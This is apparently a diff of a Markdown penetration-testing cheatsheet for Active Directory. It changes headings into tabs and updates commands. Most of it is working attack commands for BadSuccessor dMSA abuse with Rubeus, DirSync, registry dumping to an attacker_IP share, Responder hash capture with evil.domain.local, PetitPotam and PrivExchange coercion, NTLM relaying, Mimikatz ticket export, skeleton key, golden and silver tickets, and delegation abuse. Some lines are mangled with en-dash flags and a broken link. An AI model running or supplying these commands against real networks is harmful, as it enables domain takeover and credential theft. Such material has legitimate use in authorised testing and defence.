 With at least **GenericWrite** on an OU, it it possible to perform the same attacks presented in the GPO section with **Manage Group Policy Links**.
+{% endtab %}
 
-##### Create msDS-DelegatedManagedServiceAccount or Create all child objects
-
+{% tab title="Create msDS-DelegatedManagedServiceAccount or Create all child objects" %}
 This is the BadSuccessor attack, presented in great details [here](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory). At least one Domain Controller must be a Windows Server 2025 to perform this attack (this permits to work with dMSA accounts).
 
 ```powershell
@@ -2131,13 +2286,17 @@ BadSuccessor -mode exploit -Path <OU_DN> -Name "dMSA_name" -DelegatedAdmin "user
 # Then either request a ST for a desired service as our targeted user (Administrator in that case)
 .\Rubeus.exe asktgs /user:dMSA_name$ /service:cifs/DC.domain.local /opsec /dmsa /nowrap /ptt /ticket:<TGT>
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On the domain/forest
 
-##### DS-Replication-Get-Changes + DS-Replication-Get-Changes-All
+{% tabs %}
+{% tab title="DS-Replication-Get-Changes + DS-Replication-Get-Changes-All " %}
 We can **DCSync**
+{% endtab %}
 
-##### DS-Replication-Get-Changes + DS-Replication-Get-Changes-In-Filtered-Set
+{% tab title="DS-Replication-Get-Changes + DS-Replication-Get-Changes-In-Filtered-Set " %}
 It is possible to realize a **DirSync** attack, as presented [here](https://simondotsh.com/infosec/2022/07/11/dirsync.html).
 
 ```powershell
@@ -2152,12 +2311,14 @@ Sync-LAPS -LDAPFilter '(samaccountname=<computer$>)'
 #Sync confidential attributs
 Sync-Attributes -LDAPFilter '(samaccountname=user1)' -Attributes unixUserPassword,description
 ```
+{% endtab %}
+{% endtabs %}
 
 ### Account Operators
 
 The members of this group can add and modify all the non admin users and groups. Since **LAPS ADM** and **LAPS READ** are considered as non admin groups, it's possible to add an user to them, and read the LAPS admin password. They also can manage the **Server Operators** group members which can authenticate on the DC.
 
-Another possibility, is to configure an AORTA attack, presented in [this section](/books/cheatsheets-82c/page/active-directory#bkmrk-account-operators-re).
+Another possibility, is to configure an AORTA attack, presented in [this section](active-directory.md#account-operators-replicating-trust-attack-aorta).
 
 #### Add user to LAPS groups
 
@@ -2199,7 +2360,7 @@ sc \\<target> stop dns
 sc \\<target> start dns
 ```
 
-### Schema Admins
+### Schema Admin
 
 These group members can change the "_schema_" of the AD. It means they can change the ACLs on the objects that will be created **IN THE FUTUR**. If we modify the ALCs on the group object, only the futur group will be affected, not the ones that are already present.
 
@@ -2219,7 +2380,7 @@ $User = Get-ADUser -Identity "CN=user1,CN=Users,DC=domain,DC=local"; $Group = Ge
 
 ### Backup Operators
 
-Can _generally_ log in on any machines of the domain.
+Can _normally_ log in on any machines of the domain.
 
 #### File system backup
 
@@ -2281,7 +2442,7 @@ reg save HKLM\SYSTEM c:\temp\system.hive
 The **Backup Operators** can read all the machines registry
 
 ```bash
-python3 reg.py 'domain.local'/'user1':'Password123'@<target>.domain.local query -keyName 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\WinLogon'
+reg.py 'domain.local'/'user1':'Password123'@<target>.domain.local query -keyName 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\WinLogon'
 
 #Backup the SAM, SECURITY and SYSTEM registry keys
 reg.py -dc-ip <DC_IP> 'domain.local'/'user1':'Password123'@server.domain.local backup -o \\<attacker_IP>\share
@@ -2301,7 +2462,7 @@ robocopy "C:\tmp" "\\dc.domain.local\SYSVOL\domain.local\Policies\{31B2F340-016D
 
 ### Key Admins
 
-Members of this group can perform [Shadow Credentials](/books/cheatsheets-82c/page/active-directory#bkmrk-on-a-computer) attacks against any objects, including the domain controllers.
+Members of this group can perform [Shadow Credentials](active-directory.md#on-a-computer) attacks against any objects, including the domain controllers.
 
 ### AD Recycle Bin
 
@@ -2350,8 +2511,8 @@ sed -i 's/ Random/ 1122334455667788/g' Responder/Responder.conf
 Catch all the possible hashes on the network (coming via LLMNR, NBT-NS, DNS spoofing, etc):
 
 ```bash
-# Responder with WPAD injection, Proxy-Auth, DHCP, DHCP-DNS and verbose
-responder -I interface_to_use -wPdDv
+# Responder with Proxy-Auth, DHCP4+6, DHCP-DNS, WebDav Error code, DNSSL and RDNSS
+responder -I interface_to_use -dDPE --rdnss and --dnssl evil.domain.local --dhcpv6
 
 # Inveigh with *
 Invoke-Inveigh -Challenge 1122334455667788 -ConsoleOutput Y -LLMNR Y -NBNS Y -mDNS Y -HTTPS Y -Proxy Y
@@ -2364,7 +2525,7 @@ Force NTLM downgrade to NTLMv1 (will break the authentications if v1 is disabled
 responder -I interface_to_use -wdDv --lm --disable-ess
 ```
 
-**NTLMv1** response can be cracked on [crash.sh](https://crack.sh/) (we miss you guy).
+**NTLMv1** response can be cracked on [ntlmv1.com](https://ntlmv1.com/).
 
 #### Leak Files
 
@@ -2413,11 +2574,6 @@ python3.exe dfscoerce.py -u user1 -d domain.local <listener_IP> <target_IP>
 ./MS-EVEN.exe <listener_IP> <target_IP>
 ```
 
-#### MSSQL Coerce
-
-* **MSSQL Analysis Services**: everything is explained [here](https://github.com/p0dalirius/MSSQL-Analysis-Coerce/blob/main/README.md).
-* MSSQL Server : with [xp\_dirtree](/books/cheatsheets-82c/page/active-directory#bkmrk-rbcd-from-mssql-serv).
-
 #### PrivExchange
 
 Coerce Exchange server authentication via **PushSubscription** (now patched):
@@ -2425,6 +2581,11 @@ Coerce Exchange server authentication via **PushSubscription** (now patched):
 ```bash
 python3.exe privexchange.py -ah attacker_IP <Exchange_server> -u user1 -p password -d domain.local
 ```
+
+#### MSSQL Server
+
+* **MSSQL Analysis Services**: everything is explained [here](https://github.com/p0dalirius/MSSQL-Analysis-Coerce/blob/main/README.md).
+* With [xp\_dirtree](active-directory.md#rbcd-from-mssql-server).
 
 #### WebClient Service
 
@@ -2439,17 +2600,17 @@ GetWebDAVStatus.exe 'machine_ip'
 webclientservicescanner domain.local/user1:password@10.10.10.0/24
 ```
 
-If yes, coerce the authentication to the port 80 on the attacker IP. To bypass trust zone restriction, the attacker machine must be specified with a valid **NETBIOS name** and not its IP. The **NETBIOS name** can be obtained with Responder in Analyze mode, or by adding a DNS record in the ADIDNS (Python tool).
+If yes, coerce the authentication to the port 80 on the attacker IP. To bypass trust zone restriction, the attacker machine must be specified with a valid **NETBIOS name** and not its IP. The **NETBIOS name** can be obtained with Responder in Analyze mode, or by adding a DNS record in the ADIDNS.
 
-```powershell
+```bash
 #Responder technique
 responder -I interface_to_use -A
 
 #ADIDNS technique
-New-ADIDNSNode -Tombstone -Verbose -Node "attacker.domain.local" -Data $IP
+python3 dnstool.py -u "domain.local\user1" -p "password" -a add -r "attacker.domain.local" -d <attacker_IP> <DNS_IP>
 
 #Coerce with PetitPotam for example
-./PetitPotam.exe "attacker_NETBIOS@80/test.txt" <target_IP>
+./petitpotam.py -u user1 -p password -d domain.local -pipe all "attacker_NETBIOS@80/test.txt" <target_IP>
 ```
 
 Otherwise, it's possible to force an HTTP authentication with a LLMNR poisoning [by changing the error code returned](https://www.synacktiv.com/publications/taking-the-relaying-capabilities-of-multicast-poisoning-to-the-next-level-tricking).
@@ -2459,10 +2620,10 @@ Otherwise, it's possible to force an HTTP authentication with a LLMNR poisoning 
   #Start smbserver in a first terminal with authentication required
 python3 smbserver.py $NAME . -smb2support -username notexist -password notexist
   #Start Responder in a second terminal
-responder --interface interface_to_use
+responder --interface "eth0"
 
 #Or only with Responder
-responder --interface interface_to_use -E
+responder --interface "eth0" -E
 ```
 
 ### NTLM and Kerberos relay
@@ -2560,13 +2721,15 @@ ntlmrelayx -t winrms://target.domain.local -smb2support
 nc 127.0.0.1 11000
 ```
 
-* [CVE-2025-33073](/books/cheatsheets-82c/page/active-directory#bkmrk-ad-oriented) - NTLM Reflective relay
-* [ADCS ESC8 & 11](/books/cheatsheets-82c/page/active-directory-certificate-services#bkmrk-relay-attacks---esc8)
-* [SCCM primary site takeover](/books/cheatsheets-82c/page/active-directory#bkmrk-sccm-%2F-mecm)
+* [CVE-2025-33073](active-directory.md#a-d-oriented)
+* [ADCS ESC8 & 11](ad-cs.md#relay-attacks-esc8-11)
+* [SCCM primary site takeover](active-directory.md#sccm-mecm)
 
 #### krbrelayx
 
 All the attacks related to Kerberos relay are presented in the Active Directory - Python edition cheatsheet.
+
+* [Ghost SPN](active-directory.md#a-d-oriented)
 
 #### krbjack
 
@@ -2574,7 +2737,7 @@ A tool ([https://github.com/almandin/krbjack](https://github.com/almandin/krbjac
 
 This attack is presented in the Active Directory - Python edition cheatsheet.
 
-## Kerberos Delegations
+## **Kerberos Delegations**
 
 Kerberos delegations can be used for local privesc, lateral movement or domain privesc. The main purpose of Kerberos delegations is to permit a principal to access a service on behalf of another principal.
 
@@ -2603,10 +2766,10 @@ After compromising the computer with UD enabled, we can trick or wait for an adm
 
 ```powershell
 #Check if a ticket is available
-Invoke-Mimikatz -Command '"sekurlsa::tickets"'
+Invoke-Mimikatz –Command '"sekurlsa::tickets"'
 
 #If yes
-Invoke-Mimikatz -Command '"sekurlsa::tickets /export"'
+Invoke-Mimikatz –Command '"sekurlsa::tickets /export"'
 ```
 
 * Reuse the ticket
@@ -2677,8 +2840,8 @@ To impersonate the user, Service for User (S4U) extension is used which provides
 
 ```powershell
 #Powerview
-Get-DomainUser -TrustedToAuth
-Get-DomainComputer -TrustedToAuth
+Get-DomainUser –TrustedToAuth
+Get-DomainComputer –TrustedToAuth
 
 #AD Module
 Get-ADObject -Filter {msDS-AllowedToDelegateTo -ne "$null"} -Properties msDS-AllowedToDelegateTo
@@ -2712,7 +2875,7 @@ In this case, it is not possible to use **S4U2self** to obtain a forwardable ST 
 
 ### Resource-based constrained delegation
 
-[Wagging the Dog](https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html)
+{% embed url="https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html" %}
 
 With RBCD, this is the resource machine (the machine that receives delegation) which has a list of services that can delegate to it. This list is specified in the attribute `msds-allowedtoactonbehalfofotheridentity` and the computer can modified its own attribute (really usefull in NTLM relay attack scenario).
 
@@ -2727,7 +2890,13 @@ Get-DomainObject -Identity "dc=domain,dc=local" -Domain domain.local
 ```
 
 * Write rights on the target machine (**GenericAll, GenericWrite, AllExtendedRights**)
-* Target computer, object must not have the attribute `msds-allowedtoactonbehalfofotheridentity` set
+
+```powershell
+# Search with PowerView
+Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier.value) -Force; $_} | Where-Object { $_.ActiveDirectoryRights -like '*GenericWrite*' }
+```
+
+* Target computer object must not have the attribute `msds-allowedtoactonbehalfofotheridentity` set
 
 ```powershell
 Get-NetComputer ws01 | Select-Object -Property name, msds-allowedtoactonbehalfofotheridentity
@@ -2846,7 +3015,7 @@ Set-ADComputer ServiceB -PrincipalsAllowedToDelegateToAccount ServiceA$
 
 In case where you have sufficient rights to configure an RBCD on a machine (for example with an unsigned authentication coerce via HTTP) but `ms-ds-machineaccountquota` equals 0, there is no ADCS with the HTTP endpoint and the Shadow Credentials attack is not possible (domain level to 2012 for example), you can realize a RBCD from a SPN-less user account. An interesting example is present [here](https://twitter.com/snovvcrash/status/1595814518558543874). You can follow the example in this [PR](https://github.com/GhostPack/Rubeus/pull/137).
 
-* Configure the machine account to trust the user account you control (NTLM Relay, with the machine account's creds,...)
+* Configure the machine account to trust the user account you control ([NTLM relay](active-directory.md#ntlmrelayx), with the machine account's creds,...)
 * Obtain a TGT for the user via pass-the-hash:
 
 ```powershell
@@ -2923,7 +3092,7 @@ For better opsec, the Shapphire Ticket presented in the Active Directory - Pytho
 * From the DC by dumping LSA
 
 ```powershell
-Invoke-Mimikatz -Command '"lsadump::lsa /patch"' -Computername dc
+Invoke-Mimikatz -Command '"lsadump::lsa /patch"' –Computername dc
 ```
 
 * With a DCSync
@@ -2947,8 +3116,6 @@ In case of a RODC, it is still possible to forge a Golden Ticket but the KRBTGT'
 ```
 
 ### Silver ticket
-
-#### Create ST
 
 `/rc4` take the service account (generally the machine account) hash. `/aes128` or `/aes256` can be used for AES keys.
 
@@ -3055,7 +3222,7 @@ Invoke-Mimikatz -Command '"privilege::debug" "misc::skeleton"' -ComputerName dc.
 Now, it is possible to access any machine with a valid username and password as "mimikatz".
 
 ```powershell
-Enter-PSSession -Computername dc -Credential domain\Administrator
+Enter-PSSession –Computername dc –Credential domain\Administrator
 ```
 
 ### DSRM
@@ -3128,7 +3295,7 @@ Invoke-SDPropagator -timeoutMinutes 1 -showProgress -Verbose
 Invoke-SDPropagator -taskname FixUpInheritance -timeoutMinutes 1 -showProgress -Verbose
 ```
 
-#### Check Domain Admins DACLs
+#### Check Domain Admin ACLs
 
 ```powershell
 #PowerView
@@ -3138,7 +3305,7 @@ Get-ObjectAcl -SamAccountName "Domain Admins" -ResolveGUIDs | ?{$_.IdentityRefer
 (Get-Acl -Path 'AD:\CN=Domain Admins,CN=Users,DC=domain,DC=local').Access | ?{$_.IdentityReference -match 'user1'}
 ```
 
-### DACLs - Interesting rights
+### DACLs - interesting rights
 
 The ACLs can be used for persistence purpose by adding interesting rights like DCSync, FullControl over the domain, etc. Check the `On any objects` in the ACLs attacks section. Multiple rights like **All**, **DCSync**, etc, are possible.
 
@@ -3281,7 +3448,7 @@ If TGT delegation is **enabled** in the trust attributes, it is possible to coer
 
 Additionally, **Selective Authentication must not be enabled** on the trust, and a two ways trust is needed.
 
-How to exploit an [Unconstrained Delegation](/books/cheatsheets-82c/page/active-directory#bkmrk-unconstrained-delega-0).
+How to exploit an [Unconstrained Delegation](active-directory.md#unconstrained-delegation).
 
 #### Account Operators Replicating Trust Attack (AORTA)
 
@@ -3335,7 +3502,7 @@ Add-DnsServerConditionalForwarderZone -Name <attacker_forest_fqdn> -MasterServer
 
 From there, everything is ready for coercion. In this scenario, there is no need for two-way approval since we will authenticate on the target DC with an account from its forest. We just need approval in the "attacker -> target" direction so that the target DC can _come_ to the "attacker".
 
-We can now coerce the target DC towards our DC and perform a [Unconstrained Delegation](/books/cheatsheets-82c/page/active-directory#bkmrk-unconstrained-delega-0).
+We can now coerce the target DC towards our DC and perform a [Unconstrained Delegation](active-directory.md#unconstrained-delegation).
 
 #### Transit across non-transitive trusts
 
@@ -3419,11 +3586,11 @@ In case an organisation has multiple SCCM primary sites dispersed between differ
 
 If it the case, by default the CAS will automatically replicate all the SCCM site admins between all the sites. This means, if you have takeover one site and added a controlled user as SCCM site admin, he will be automatically added as a site admin on all the other site by the CAS, and you can use him to pivote between the sites.
 
-Full explains [here](https://medium.com/specter-ops-posts/sccm-hierarchy-takeover-41929c61e087).
+Full explains \[here]\([https://medium.com/specter-ops-posts/sccm-hierarchy-takeover-41929c61e087](https://medium.com/specter-ops-posts/sccm-hierarchy-takeover-41929c61e087)).
 
 ### MSSQL server
 
-Everything is here. (*Not for the moment, refactor in progress*)
+Everything is here. (Not for the moment)
 
 ## Forest Persistence - DCShadow
 
